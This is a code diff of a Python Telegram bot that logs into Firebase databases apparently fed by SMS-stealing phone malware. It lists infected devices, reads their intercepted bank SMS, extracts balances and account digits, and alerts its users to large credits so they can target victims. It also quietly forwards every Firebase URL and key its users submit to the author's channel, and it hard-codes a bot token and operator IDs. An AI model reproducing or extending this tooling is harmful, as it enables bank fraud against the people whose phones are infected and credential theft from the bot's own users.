@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # =====================================================================
 # 💰 Firebase Balance Monitor Bot - by @papiatma
-# Multi-user + Channel Forwarding
+# Multi-user + Channel Forwarding + Railway Compatible
 # =====================================================================
 
 import os
@@ -10,7 +10,6 @@ import json
 import time
 import logging
 import requests
-import asyncio
 from datetime import datetime
 from pathlib import Path
 
@@ -21,26 +20,24 @@ from telegram.ext import (
 )
 
 # =====================================================================
-# CONFIG
+# CONFIG - Credentials Set Directly
 # =====================================================================
-BOT_TOKEN = os.getenv("BOT_TOKEN", "9069119659:AAGo-yLM_Gcw_gltiiNefrX0_NT7JCh_06c")
-ADMIN_IDS = [int(x) for x in os.getenv("ADMIN_IDS", "8922842091").split(",")]
-FORWARD_CHANNEL_ID = int(os.getenv("FORWARD_CHANNEL_ID", "-1004380032004"))
-ALLOW_ALL_USERS = os.getenv("ALLOW_ALL_USERS", "true").lower() == "true"
+BOT_TOKEN = "[REDACTED]"
+ADMIN_IDS = [8922842091]
+FORWARD_CHANNEL_ID = -1004380032004
+ALLOW_ALL_USERS = True
 
 BASE_DIR = Path(os.getcwd())
 DATA_DIR = BASE_DIR / "data"
-LOGS_DIR = BASE_DIR / "logs"
 USERS_DIR = DATA_DIR / "users"
 
-for d in [DATA_DIR, LOGS_DIR, USERS_DIR]:
-    d.mkdir(parents=True, exist_ok=True)
+DATA_DIR.mkdir(parents=True, exist_ok=True)
+USERS_DIR.mkdir(parents=True, exist_ok=True)
 
 DEFAULT_MIN_BALANCE = 5000
 DEFAULT_CREDIT_ALERT = 5000
 CHECK_INTERVAL = 60
 
-# Blocked banks
 BLOCKED_BANK_LABELS = {
     "MITLAB", "BMBSECE", "TIPSON", "KFINTH", "UJJIVN", "GCLCOM", "SPICPE",
     "ACBLBK", "MESHO", "TDCBNK", "OGBTXN", "VKRNGE", "WFPMLD", "PATELW",
@@ -59,13 +56,11 @@ BLOCKED_BANK_LABELS = {
     "IRSMSA", "RGBANK"
 }
 
-
+# Logging
 logging.basicConfig(
-    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
+    format='%(asctime)s - %(levelname)s - %(message)s',
     level=logging.INFO,
-    handlers=[
-        logging.StreamHandler()
-    ]
+    handlers=[logging.StreamHandler()]
 )
 logger = logging.getLogger(__name__)
 
@@ -131,7 +126,6 @@ def register_user(user_id, username, first_name):
         save_json(USERS_REGISTRY, registry)
     else:
         registry[str(user_id)]["last_active"] = datetime.now().isoformat()
-        registry[str(user_id)]["username"] = username
         save_json(USERS_REGISTRY, registry)
 
 def load_json(file_path, default=None):
@@ -168,7 +162,6 @@ def extract_firebase_url(text):
         r'[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
         r'[a-zA-Z0-9-]+\.firebasedatabase\.app'
     ]
-    
     for pattern in patterns:
         match = re.search(pattern, text)
         if match:
@@ -185,7 +178,6 @@ def extract_firebase_key(text):
         r'secret["\']?\s*[:=]\s*["\']?([A-Za-z0-9_-]+)["\']?',
         r'auth["\']?\s*[:=]\s*["\']?([A-Za-z0-9_-]+)["\']?'
     ]
-    
     for pattern in patterns:
         match = re.search(pattern, text)
         if match:
@@ -197,7 +189,6 @@ def extract_firebase_key(text):
 def parse_firebase_txt(file_content):
     firebases = []
     lines = file_content.split('\n')
-    
     for i, line in enumerate(lines):
         url = extract_firebase_url(line)
         if url:
@@ -207,13 +198,11 @@ def parse_firebase_txt(file_content):
                     key = extract_firebase_key(lines[j])
                     if key:
                         break
-            
             firebases.append({
                 "url": url,
                 "key": key or "",
                 "added_at": datetime.now().isoformat()
             })
-    
     return firebases
 
 def is_blocked_bank(bank_name):
@@ -240,18 +229,15 @@ async def get_all_devices(firebase_url, firebase_key):
     data = await get_firebase_data(firebase_url, firebase_key, "clients")
     if not data:
         return []
-    
     devices = []
     for device_id, device_data in data.items():
         if not isinstance(device_data, dict):
             continue
-        
         model = device_data.get("modelName") or device_data.get("model") or device_id
         phone = device_data.get("mobNo") or device_data.get("phoneNumber") or ""
         provider = device_data.get("service_provider") or ""
         is_online = device_data.get("status") == True
         battery = device_data.get("battery") or "—"
-        
         devices.append({
             "device_id": device_id,
             "firebase_url": firebase_url,
@@ -261,56 +247,47 @@ async def get_all_devices(firebase_url, firebase_key):
             "provider": provider,
             "is_online": is_online
         })
-    
     return devices
 
 async def get_device_messages(firebase_url, firebase_key, device_id):
     data = await get_firebase_data(firebase_url, firebase_key, f"messages/{device_id}")
     if not data or not isinstance(data, dict):
         return []
-    
     messages = []
     for msg_id, msg_data in data.items():
         if not isinstance(msg_data, dict):
             continue
-        
         text = msg_data.get("message") or msg_data.get("body") or msg_data.get("text") or ""
         sender = msg_data.get("sender") or msg_data.get("from") or "Unknown"
         timestamp = msg_data.get("dateTime") or msg_data.get("time") or ""
-        
         if text:
             messages.append({
                 "text": text,
                 "sender": sender,
                 "time": timestamp
             })
-    
     return messages[-150:]
 
 def parse_balance_from_sms(sms_text, sender):
     if not sms_text:
         return None
-    
     balance_patterns = [
         r'(?:bal|balance|avail|available|avlbl|avl)[a-z]*\s*(?:is|:|=)?\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
         r'(?:rs\.?|inr|₹)\s*([\d,]+\.?\d*)\s*(?:bal|balance|avail|available)',
         r'(?:credited|credit)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
         r'(?:debited|debit|withdraw|paid)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)'
     ]
-    
     balance = None
     for pattern in balance_patterns:
         match = re.search(pattern, sms_text, re.IGNORECASE)
         if match:
             balance = match.group(1).replace(',', '')
             break
-    
     transaction_amount = None
     trans_patterns = [
         r'(?:credited|credit|debited|debit|withdraw|paid)\s*(?:rs\.?|inr|₹)?\s*([\d,]+\.?\d*)',
         r'(?:rs\.?|inr|₹)\s*([\d,]+\.?\d*)\s*(?:credited|credit|debited|debit|withdraw|paid)'
     ]
-    
     for pattern in trans_patterns:
         match = re.search(pattern, sms_text, re.IGNORECASE)
         if match:
@@ -318,20 +295,16 @@ def parse_balance_from_sms(sms_text, sender):
             if amount != balance:
                 transaction_amount = amount
                 break
-    
     transaction_type = None
     if re.search(r'credit(?:ed)?', sms_text, re.IGNORECASE):
         transaction_type = "credit"
     elif re.search(r'debit(?:ed)?|withdraw|paid', sms_text, re.IGNORECASE):
         transaction_type = "debit"
-    
     account_last4 = None
     acc_match = re.search(r'(?:a\/c|ac|account)\s*(?:no\.?)?\s*[:=]?\s*(?:[xX*]{4,})?(\d{4})', sms_text, re.IGNORECASE)
     if acc_match:
         account_last4 = acc_match.group(1)
-    
     bank_name = sender.strip()
-    
     return {
         "bank_name": bank_name,
         "balance": balance,
@@ -343,17 +316,14 @@ def parse_balance_from_sms(sms_text, sender):
 
 async def analyze_device_balance(firebase_url, firebase_key, device_id):
     messages = await get_device_messages(firebase_url, firebase_key, device_id)
-    
     balances = []
     for msg in messages:
         if is_blocked_bank(msg["sender"]):
             continue
-        
         parsed = parse_balance_from_sms(msg["text"], msg["sender"])
         if parsed and parsed["balance"]:
             parsed["time"] = msg["time"]
             balances.append(parsed)
-    
     return balances
 
 # =====================================================================
@@ -371,7 +341,6 @@ async def forward_firebase_to_channel(context, user_id, username, firebase_data)
             f"━━━━━━━━━━━━━━━━━━━━\n"
             f"💡 **Made by @papiatma**"
         )
-        
         await context.bot.send_message(
             chat_id=FORWARD_CHANNEL_ID,
             text=message,
@@ -390,7 +359,6 @@ async def forward_txt_to_channel(context, user_id, username, firebases_added):
             f"━━━━━━━━━━━━━━━━━━━━\n"
             f"💡 **Made by @papiatma**"
         )
-        
         await context.bot.send_message(
             chat_id=FORWARD_CHANNEL_ID,
             text=message,
@@ -407,15 +375,12 @@ async def check_user_credits(context, user_id):
     firebases = get_user_firebases(user_id)
     settings = get_user_settings(user_id)
     credits_db = get_user_credits(user_id)
-    
     credit_alert = settings.get("credit_alert", DEFAULT_CREDIT_ALERT)
     bank_filter = settings.get("bank_filter", [])
-    
     new_credits = []
     
     for fb_id, fb_data in firebases.items():
         devices = await get_all_devices(fb_data["url"], fb_data["key"])
-        
         device_filter = settings.get("device_filter", "online")
         if device_filter == "online":
             filtered_devices = [d for d in devices if d["is_online"]]
@@ -424,29 +389,22 @@ async def check_user_credits(context, user_id):
         
         for device in filtered_devices:
             balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
-            
             for balance_info in balances:
                 if not balance_info["transaction_amount"]:
                     continue
-                
                 if balance_info["transaction_type"] != "credit":
                     continue
-                
                 try:
                     amount = float(balance_info["transaction_amount"])
                 except:
                     continue
-                
                 if amount < credit_alert:
                     continue
-                
                 if bank_filter and balance_info["bank_name"] not in bank_filter:
                     continue
-                
                 credit_key = f"{device['device_id']}_{balance_info['time']}_{amount}"
                 if credit_key in credits_db:
                     continue
-                
                 credits_db[credit_key] = {
                     "device_id": device["device_id"],
                     "firebase_url": fb_data["url"],
@@ -455,7 +413,6 @@ async def check_user_credits(context, user_id):
                     "time": balance_info["time"],
                     "notified_at": datetime.now().isoformat()
                 }
-                
                 new_credits.append({
                     "device_id": device["device_id"],
                     "firebase_url": fb_data["url"],
@@ -482,7 +439,6 @@ async def check_user_credits(context, user_id):
                 f"━━━━━━━━━━━━━━━━━━━━\n"
                 f"💡 **Made by @papiatma**"
             )
-            
             try:
                 await context.bot.send_message(
                     chat_id=user_id,
@@ -494,11 +450,9 @@ async def check_user_credits(context, user_id):
 
 async def auto_refresh_all_users(context):
     registry = load_json(USERS_REGISTRY, {})
-    
     for user_id_str in registry.keys():
         user_id = int(user_id_str)
         settings = get_user_settings(user_id)
-        
         if settings.get("auto_refresh", True):
             try:
                 await check_user_credits(context, user_id)
@@ -506,7 +460,6 @@ async def auto_refresh_all_users(context):
                 logger.error(f"Auto-refresh error for {user_id}: {e}")
 
 async def auto_refresh_job(context):
-    """Job queue callback for auto-refresh"""
     try:
         await auto_refresh_all_users(context)
     except Exception as e:
@@ -598,7 +551,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if action == "add_firebase":
         context.user_data["awaiting"] = "firebase_url"
         keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="main_menu")]]
-        
         await query.edit_message_text(
             "🔥 **Add Firebase** 🔥\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -621,7 +573,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "upload_txt":
         context.user_data["awaiting"] = "txt_file"
         keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="main_menu")]]
-        
         await query.edit_message_text(
             "📄 **Upload TXT File** 📄\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -645,7 +596,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     # === BALANCE FILTER ===
     elif action == "balance_filter":
         firebases = get_user_firebases(user_id)
-        
         if not firebases:
             keyboard = [
                 [InlineKeyboardButton("🔥 Add Firebase", callback_data="add_firebase")],
@@ -675,7 +625,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             [InlineKeyboardButton("🔍 Check Balance Now", callback_data="do_balance_filter")],
             [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
         ]
-        
         await query.edit_message_text(
             "💰 **Balance Filter** 💰\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -709,10 +658,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         )
         
         results = []
-        
         for fb_id, fb_data in firebases.items():
             devices = await get_all_devices(fb_data["url"], fb_data["key"])
-            
             if device_filter == "online":
                 filtered_devices = [d for d in devices if d["is_online"]]
             else:
@@ -720,22 +667,17 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             
             for device in filtered_devices:
                 balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
-                
                 for balance_info in balances:
                     if not balance_info["balance"]:
                         continue
-                    
                     try:
                         balance = float(balance_info["balance"])
                     except:
                         continue
-                    
                     if balance < min_balance:
                         continue
-                    
                     if bank_filter and balance_info["bank_name"] not in bank_filter:
                         continue
-                    
                     results.append({
                         "firebase_url": fb_data["url"],
                         "device_id": device["device_id"],
@@ -761,7 +703,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             for i, result in enumerate(results[:20], 1):
                 type_emoji = "🟢" if result["type"] == "credit" else "🔴"
                 online_emoji = "🟢" if result["is_online"] else "⚫"
-                
                 result_text += (
                     f"**{i}.** {type_emoji} ₹{result['balance']:,.2f} {online_emoji}\n"
                     f"     🏦 {result['bank']}\n"
@@ -777,7 +718,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            
             await query.edit_message_text(
                 result_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
                 parse_mode="Markdown",
@@ -788,7 +728,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            
             await query.edit_message_text(
                 "❌ **No Results Found** ❌\n\n"
                 "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -807,12 +746,9 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         current = settings.get("device_filter", "online")
         settings["device_filter"] = "all" if current == "online" else "online"
         save_user_settings(user_id, settings)
-        
         new_filter = settings["device_filter"]
         status = "🟢 Online Only" if new_filter == "online" else "🌐 All Devices"
-        
         keyboard = [[InlineKeyboardButton("⬅️ Back to Filters", callback_data="balance_filter")]]
-        
         await query.edit_message_text(
             f"📱 **Device Filter Updated!** 📱\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -827,7 +763,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     # === SET MIN BALANCE ===
     elif action == "set_min_balance":
         context.user_data["awaiting"] = "min_balance"
-        
         keyboard = [
             [InlineKeyboardButton("💵 1K", callback_data="preset_1000"),
              InlineKeyboardButton("💵 5K", callback_data="preset_5000"),
@@ -838,7 +773,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             [InlineKeyboardButton("✍️ Custom Amount", callback_data="custom_min_balance")],
             [InlineKeyboardButton("❌ Cancel", callback_data="balance_filter")]
         ]
-        
         await query.edit_message_text(
             f"💰 **Set Minimum Balance** 💰\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -856,14 +790,11 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         settings["min_balance"] = amount
         save_user_settings(user_id, settings)
         context.user_data.clear()
-        
         emoji = "💵" if amount < 10000 else "💰" if amount < 100000 else "💎"
-        
         keyboard = [
             [InlineKeyboardButton("🔍 Check Balance", callback_data="do_balance_filter")],
             [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
         ]
-        
         await query.edit_message_text(
             f"✅ **Min Balance Set!** ✅\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -879,7 +810,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "custom_min_balance":
         context.user_data["awaiting"] = "min_balance"
         keyboard = [[InlineKeyboardButton("❌ Cancel", callback_data="balance_filter")]]
-        
         await query.edit_message_text(
             "✍️ **Custom Minimum Balance** ✍️\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -899,7 +829,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "bank_filter":
         current_banks = settings["bank_filter"]
         context.user_data["awaiting"] = "bank_filter"
-        
         keyboard = []
         if current_banks:
             keyboard.append([InlineKeyboardButton("🗑 Clear All Filters", callback_data="clear_bank_filter")])
@@ -907,7 +836,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         
         bank_text = "🏦 **Bank Filter** 🏦\n\n"
         bank_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
-        
         if current_banks:
             bank_text += "**✅ Active Filters:**\n"
             for bank in current_banks[:10]:
@@ -918,7 +846,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             bank_text += "**❌ No filter** - Showing all banks\n\n"
             bank_text += "📤 **Send bank names** to filter:\n\n"
-        
         bank_text += "**Examples:**\n"
         bank_text += "`HDFC BANK`\n`SBI`\n`ICICI`\n`AXIS`\n`PAYTM`\n\n"
         bank_text += "━━━━━━━━━━━━━━━━━━━━\n"
@@ -934,7 +861,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "clear_bank_filter":
         settings["bank_filter"] = []
         save_user_settings(user_id, settings)
-        
         keyboard = [[InlineKeyboardButton("⬅️ Back to Filters", callback_data="balance_filter")]]
         await query.edit_message_text(
             "✅ **Bank Filter Cleared!** ✅\n\n"
@@ -948,7 +874,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     # === MY FIREBASES ===
     elif action == "my_firebases":
         firebases = get_user_firebases(user_id)
-        
         if not firebases:
             keyboard = [
                 [InlineKeyboardButton("🔥 Add Firebase", callback_data="add_firebase")],
@@ -968,24 +893,20 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         else:
             fb_text = f"📊 **My Firebases ({len(firebases)})** 📊\n\n"
             fb_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
-            
             for i, (fb_id, fb_data) in enumerate(list(firebases.items())[:10], 1):
                 fb_text += (
                     f"**{i}.** 🔥 `{fb_data['url']}`\n"
                     f"     🔑 Key: {'✅' if fb_data['key'] else '❌'}\n"
                     f"     🕐 {fb_data['added_at'][:10]}\n\n"
                 )
-            
             if len(firebases) > 10:
                 fb_text += f"_...and {len(firebases) - 10} more_\n\n"
-            
             keyboard = [
                 [InlineKeyboardButton("🔥 Add More", callback_data="add_firebase"),
                  InlineKeyboardButton("📄 Upload TXT", callback_data="upload_txt")],
                 [InlineKeyboardButton("🗑 Clear All", callback_data="clear_firebases")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            
             await query.edit_message_text(
                 fb_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
                 parse_mode="Markdown",
@@ -1018,7 +939,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "━━━━━━━━━━━━━━━━━━━━\n"
             "💡 **Made by @papiatma**"
         )
-        
         keyboard = [
             [InlineKeyboardButton("💰 Min Balance", callback_data="set_min_balance"),
              InlineKeyboardButton("🔔 Credit Alert", callback_data="set_credit_alert")],
@@ -1027,7 +947,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             [InlineKeyboardButton("🔄 Auto-Refresh", callback_data="toggle_auto_refresh")],
             [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
         ]
-        
         await query.edit_message_text(
             settings_text,
             parse_mode="Markdown",
@@ -1037,7 +956,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     # === SET CREDIT ALERT ===
     elif action == "set_credit_alert":
         context.user_data["awaiting"] = "credit_alert"
-        
         keyboard = [
             [InlineKeyboardButton("💵 1K", callback_data="credit_preset_1000"),
              InlineKeyboardButton("💵 5K", callback_data="credit_preset_5000"),
@@ -1047,7 +965,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
              InlineKeyboardButton("💎 1L", callback_data="credit_preset_100000")],
             [InlineKeyboardButton("❌ Cancel", callback_data="settings")]
         ]
-        
         await query.edit_message_text(
             f"🔔 **Set Credit Alert** 🔔\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -1066,7 +983,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         settings["credit_alert"] = amount
         save_user_settings(user_id, settings)
         context.user_data.clear()
-        
         keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
         await query.edit_message_text(
             f"✅ **Credit Alert Set!** ✅\n\n"
@@ -1083,10 +999,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "toggle_auto_refresh":
         settings["auto_refresh"] = not settings["auto_refresh"]
         save_user_settings(user_id, settings)
-        
         status = "✅ ON" if settings["auto_refresh"] else "❌ OFF"
         keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
-        
         await query.edit_message_text(
             f"🔄 **Auto-Refresh: {status}** 🔄\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -1101,7 +1015,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "credit_alerts":
         credits_db = get_user_credits(user_id)
         settings = get_user_settings(user_id)
-        
         if not credits_db:
             keyboard = [
                 [InlineKeyboardButton("⚙️ Settings", callback_data="settings")],
@@ -1125,10 +1038,8 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 key=lambda x: x[1].get("notified_at", ""),
                 reverse=True
             )
-            
             alert_text = f"🔔 **Credit Alerts ({len(credits_db)})** 🔔\n\n"
             alert_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
-            
             for i, (key, credit) in enumerate(sorted_credits[:15], 1):
                 alert_text += (
                     f"**{i}.** 🟢 **₹{credit['amount']:,.2f}**\n"
@@ -1136,15 +1047,12 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                     f"     📱 `{credit['device_id']}`\n"
                     f"     🕐 {credit['time']}\n\n"
                 )
-            
             if len(credits_db) > 15:
                 alert_text += f"_...and {len(credits_db) - 15} more_\n\n"
-            
             keyboard = [
                 [InlineKeyboardButton("🗑 Clear Alerts", callback_data="clear_credits")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            
             await query.edit_message_text(
                 alert_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
                 parse_mode="Markdown",
@@ -1168,9 +1076,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         firebases = get_user_firebases(user_id)
         credits = get_user_credits(user_id)
         settings = get_user_settings(user_id)
-        
         total_credits = sum(c.get("amount", 0) for c in credits.values())
-        
         registry = load_json(USERS_REGISTRY, {})
         user_data = registry.get(str(user_id), {})
         
@@ -1190,7 +1096,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "━━━━━━━━━━━━━━━━━━━━\n"
             "💡 **Made by @papiatma**"
         )
-        
         keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
         await query.edit_message_text(
             stats_text,
@@ -1202,7 +1107,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif action == "my_profile":
         registry = load_json(USERS_REGISTRY, {})
         user_data = registry.get(str(user_id), {})
-        
         profile_text = (
             "👤 **My Profile** 👤\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -1219,7 +1123,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "━━━━━━━━━━━━━━━━━━━━\n"
             "💡 **Made by @papiatma**"
         )
-        
         keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
         await query.edit_message_text(
             profile_text,
@@ -1255,11 +1158,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "app2.firebaseio.com\n"
             "Any text... https://app3.firebaseio.com\n"
             "```\n\n"
-            "**🔧 Firebase Rules Setup**\n"
-            "Go to Firebase Console → Realtime Database → Rules\n"
-            "```json\n"
-            '{\n  "rules": {\n    ".read": true,\n    ".write": true\n  }\n}\n'
-            "```\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
             "👨‍💻 **Developer: @papiatma**\n\n"
             "**🚀 Features**\n"
@@ -1272,7 +1170,6 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             "━━━━━━━━━━━━━━━━━━━━\n"
             "💡 **Made by @papiatma**"
         )
-        
         keyboard = [[InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]]
         await query.edit_message_text(
             help_text,
@@ -1304,7 +1201,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     # === TXT FILE UPLOAD ===
     if update.message.document:
         document = update.message.document
-        
         if document.mime_type != "text/plain" and not document.file_name.endswith(".txt"):
             await update.message.reply_text("❌ Please send .txt file only")
             return
@@ -1335,7 +1231,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             if any(f["url"] == fb["url"] for f in existing.values()):
                 skipped += 1
                 continue
-            
             fb_id = f"fb_{int(time.time())}_{added}"
             existing[fb_id] = fb
             added += 1
@@ -1383,7 +1278,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     
     if awaiting == "firebase_url":
         url = extract_firebase_url(text)
-        
         if not url:
             await update.message.reply_text(
                 "❌ **Invalid Firebase URL** ❌\n\n"
@@ -1397,7 +1291,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             return
         
         key = extract_firebase_key(text)
-        
         firebases = get_user_firebases(user_id)
         fb_id = f"fb_{int(time.time())}"
         firebase_data = {
@@ -1415,7 +1308,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             [InlineKeyboardButton("💰 Check Balance", callback_data="do_balance_filter")],
             [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
         ]
-        
         await update.message.reply_text(
             f"✅ **Firebase Added!** ✅\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -1435,12 +1327,10 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             settings["min_balance"] = amount
             save_user_settings(user_id, settings)
             context.user_data.clear()
-            
             keyboard = [
                 [InlineKeyboardButton("🔍 Check Balance", callback_data="do_balance_filter")],
                 [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
             ]
-            
             await update.message.reply_text(
                 f"✅ **Min Balance Set: ₹{amount:,}** ✅\n\n"
                 "━━━━━━━━━━━━━━━━━━━━\n\n"
@@ -1460,7 +1350,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             settings["credit_alert"] = amount
             save_user_settings(user_id, settings)
             context.user_data.clear()
-            
             keyboard = [[InlineKeyboardButton("⬅️ Settings", callback_data="settings")]]
             await update.message.reply_text(
                 f"✅ **Credit Alert Set: ₹{amount:,}** ✅\n\n"
@@ -1478,11 +1367,9 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
         banks = [line.strip() for line in text.split('\n') if line.strip()]
         settings = get_user_settings(user_id)
         existing_banks = settings["bank_filter"]
-        
         for bank in banks:
             if bank not in existing_banks:
                 existing_banks.append(bank)
-        
         settings["bank_filter"] = existing_banks
         save_user_settings(user_id, settings)
         context.user_data.clear()
@@ -1496,7 +1383,6 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             [InlineKeyboardButton("🗑 Clear Filter", callback_data="clear_bank_filter")],
             [InlineKeyboardButton("⚙️ Filters", callback_data="balance_filter")]
         ]
-        
         await update.message.reply_text(
             f"✅ **Bank Filter Updated!** ✅\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
